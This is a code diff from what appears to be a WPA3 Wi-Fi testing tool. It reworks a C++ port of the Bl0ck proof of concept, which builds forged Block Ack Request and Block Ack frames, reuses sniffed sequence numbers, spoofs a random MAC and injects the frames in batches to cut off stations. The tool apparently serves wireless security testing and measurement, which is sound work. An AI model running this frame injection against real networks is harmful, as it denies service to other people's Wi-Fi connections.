@@ -34,17 +34,15 @@
 
 // rewrite from python
 // https://github.com/efchatz/Bl0ck/tree/main?tab=readme-ov-file
-
 namespace wpa3_tester::bl0ck_attack {
 using namespace std;
 using namespace filesystem;
 using namespace chrono;
 using json = nlohmann::json;
 
-static frame_raw_t make_bar_or_ba_frame(
-	const uint8_t subtype, const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t fn, const uint16_t sn) {
+static frame_raw_t make_bar_frame_with_ssc(
+	const uint8_t subtype, const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t ssc) {
 	const auto rt = radiotap::make_tx_inject_hdr(radiotap::TX_NOACK | radiotap::TX_ORDER);
-	const auto ssc = dot11::make_seq_ctl(sn, fn);
 	const dot11::BARHdr hdr{
 		{ { dot11::make_fc0(dot11::TYPE_CTRL, subtype), 0x00 }, 0, ap_mac, sta_mac }, dot11::BAR_CTRL_COMPRESSED, ssc
 	};
@@ -53,6 +51,11 @@ static frame_raw_t make_bar_or_ba_frame(
 	const auto *p = reinterpret_cast<const uint8_t *>(&hdr);
 	raw.insert(raw.end(), p, p + sizeof(hdr));
 	return raw;
+}
+
+static frame_raw_t make_bar_or_ba_frame(
+	const uint8_t subtype, const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t fn, const uint16_t sn) {
+	return make_bar_frame_with_ssc(subtype, ap_mac, sta_mac, dot11::make_seq_ctl(sn, fn));
 }
 
 // Bl0ck PoC payload from Bl0ck/exploits/BAR_BA.py
@@ -72,18 +75,20 @@ frame_raw_t get_BAR_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const u
 frame_raw_t get_BA_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t fn, const uint16_t sn) {
 	auto raw = make_bar_or_ba_frame(dot11::CTRL_BA, ap_mac, sta_mac, fn, sn);
 	// FN=4 (B2-B1=2, B0=0) selects the 32-octet Block Ack Bitmap
-	const size_t fill_bytes = BL0CK_BA_BITMAP_SIZE - BL0CK_PAYLOAD_TAIL.size();
+	constexpr size_t fill_bytes = BL0CK_BA_BITMAP_SIZE - BL0CK_PAYLOAD_TAIL.size();
 	raw.insert(raw.end(), fill_bytes, BL0CK_PAYLOAD_FILL);
 	raw.insert(raw.end(), BL0CK_PAYLOAD_TAIL.begin(), BL0CK_PAYLOAD_TAIL.end());
 	return raw;
 }
 
-static constexpr uint16_t BAR_SN_ADVANCE = 16;
+frame_raw_t get_BARS_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t seq_ctl) {
+	// BAR_SC.py sends only the 4-byte BAR control (compressed) + exact sniffer SSC, no trailing payload.
+	return make_bar_frame_with_ssc(dot11::CTRL_BAR, ap_mac, sta_mac, seq_ctl);
+}
 
 struct BARSContext {
-	atomic<uint16_t> current_sn{ 0 };
-	atomic<uint8_t> current_fn{ 0 };
-	atomic<bool> has_sn{ false };
+	atomic<uint16_t> current_sc{ 0 };
+	atomic<bool> has_sc{ false };
 	atomic<bool> stop{ false };
 };
 
@@ -98,12 +103,11 @@ static void bars_sniffer_thread(const MacAddr &dst_mac, const string &iface, BAR
 			const uint16_t rt_len = radiotap::get_rt_len(raw);
 			const auto *qos = dot11::parse_qos_data(raw, rt_len);
 			if(!qos) { return nullopt; }
-			const uint16_t sn = (qos->seq_num() + BAR_SN_ADVANCE) % dot11::SEQ_NUM_MOD;
-			const uint8_t fn = qos->frag_num();
-			ctx.current_sn.store(sn);
-			ctx.current_fn.store(fn);
-			ctx.has_sn.store(true);
-			log(LogLevel::DEBUG, "Sniffer: Updated SSN={} FN={}", sn, fn);
+			// keep the exact Sequence Control (SN + FN) from the captured QoS Data frame
+			const uint16_t sc = qos->hdr.seq_ctl;
+			ctx.current_sc.store(sc);
+			ctx.has_sc.store(true);
+			log(LogLevel::DEBUG, "Sniffer: Updated SSN={} FN={} (SC=0x{:04x})", qos->seq_num(), qos->frag_num(), sc);
 			return nullopt;
 		},
 		iface,
@@ -114,8 +118,10 @@ void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, c
 	const string &attack_type, const int duration_sec, const bool is_random, const int ms_interval) {
 	assert(attack_type == "BAR" || attack_type == "BA" || attack_type == "BARS");
 	log(LogLevel::INFO, "Starting bl0ck exploit - Type: {}", attack_type);
-	auto [fd, addr] = get_unblocking_socket(iface);
+	const RawSocket sock = get_unblocking_socket(iface);
 	log(LogLevel::INFO, "Sending frames - Duration: {} sec, Concurrent frames: {}", duration_sec, frame_in_batch);
+	const MacAddr sta_hw = is_random ? hw_capabilities::rand_mac() : sta_mac;
+	if(is_random) { log(LogLevel::INFO, "Using random transmitter MAC {} for whole attack", sta_hw.to_string()); }
 	BARSContext bars_ctx;
 	// ReSharper disable once CppTooWideScope // if in BARS/BA if, join after emplace
 	optional<jthread> sniffer_thread;
@@ -124,25 +130,37 @@ void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, c
 	}
 	int iteration = 0;
 	const auto end_time = steady_clock::now() + seconds(duration_sec);
+	if(attack_type == "BARS") {
+		// BAR_SC.py waits until a valid QoS Data frame is observed before sending.
+		while(steady_clock::now() < end_time && !bars_ctx.has_sc.load()) { interruptible_sleep(milliseconds(10)); }
+		if(!bars_ctx.has_sc.load()) {
+			bars_ctx.stop.store(true);
+			log(LogLevel::WARNING, "BARS: no AP->STA QoS Data frame captured, not sending forged BAR");
+			return;
+		}
+	}
 	while(steady_clock::now() < end_time) {
-		const MacAddr sta_hw = is_random ? hw_capabilities::rand_mac() : sta_mac;
 		frame_raw_t frame;
 		if(attack_type == "BAR") {
 			frame = get_BAR_frame(ap_mac, sta_hw);
 		} else if(attack_type == "BA") {
 			frame = get_BA_frame(ap_mac, sta_hw);
 		} else {
-			frame = get_BAR_frame(ap_mac, sta_hw, bars_ctx.current_fn.load(), bars_ctx.current_sn.load());
+			frame = get_BARS_frame(ap_mac, sta_hw, bars_ctx.current_sc.load());
 		}
 		log(LogLevel::DEBUG, "Sending batch {}", iteration);
 		for(int i = 0; i < frame_in_batch; ++i) {
-			sendto(
-				fd, frame.data(), frame.size(), MSG_DONTWAIT, reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
+			sendto(sock.fd,
+				frame.data(),
+				frame.size(),
+				MSG_DONTWAIT,
+				reinterpret_cast<const sockaddr *>(&sock.addr),
+				sizeof(sock.addr));
 		}
 		interruptible_sleep(milliseconds(ms_interval));
 		iteration++;
 	}
-	close(fd);
+	bars_ctx.stop.store(true);
 	log(LogLevel::INFO, "Block attack completed after {} iterations", iteration);
 }
 
@@ -256,11 +274,11 @@ void stats_bl0ck_attack(const RunStatus &rs) {
 		elements,
 		{
 			// ----- protected with MFP (action frames)
-			{ "attacker", "wlan.fixed.action_code == 0x00", "ADDBA req", "blue" },
-			{ "attacker", "wlan.fixed.action_code == 0x01", "ADDBA res", "blue" },
-			{ "attacker", "wlan.fixed.action_code == 0x02", "DELBA", "blue" },
-			{ "attacker", "(wlan.fc.type_subtype == 0x0018) && (wlan.fixed.ssc.fragment == 4)", "BAR_fn4", "cyan" },
-			{ "attacker", "(wlan.fc.type_subtype == 0x0019) && (wlan.fixed.ssc.fragment == 4)", "BA_fn4", "purple" },
+			{ ba_src, "wlan.fixed.action_code == 0x00", "ADDBA req", "blue" },
+			{ ba_src, "wlan.fixed.action_code == 0x01", "ADDBA res", "blue" },
+			{ ba_src, "wlan.fixed.action_code == 0x02", "DELBA", "blue" },
+			{ ba_src, "(wlan.fc.type_subtype == 0x0018) && (wlan.fixed.ssc.fragment == 4)", "BAR_fn4", "cyan" },
+			{ ba_src, "(wlan.fc.type_subtype == 0x0019) && (wlan.fixed.ssc.fragment == 4)", "BA_fn4", "purple" },
 		});
 	if(auto ampdu = observer::trace_cmd::get_bl0ck_logs(rs, "ap"); !ampdu.empty()) {
 		elements.push_back(make_unique<GraphStairs<observer::trace_cmd::AmpduAction>>(
